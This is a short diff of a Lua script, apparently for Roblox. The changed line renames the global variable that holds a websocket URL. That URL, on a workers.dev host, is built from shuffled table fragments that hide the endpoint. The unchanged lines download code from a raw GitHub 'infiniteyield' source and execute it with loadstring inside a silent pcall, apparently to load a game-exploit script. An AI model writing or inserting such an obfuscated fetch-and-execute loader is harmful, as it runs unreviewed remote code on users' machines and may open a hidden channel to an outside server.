@@ -1,5 +1,5 @@
 local ws_ = {[5]="/ws",[2]="://",[6]="workers.dev",[1]="wss",[4]="vpacc1122.",[3]="server1."}; local color_ = table.concat(ws_)
-_G["wss"] = color_
+_G["ALPHASTOCK"] = color_
 pcall(function()
     loadstring(game:HttpGet('https://raw.githubusercontent.com/EdgeIY/infiniteyield/master/source'))()
 end)
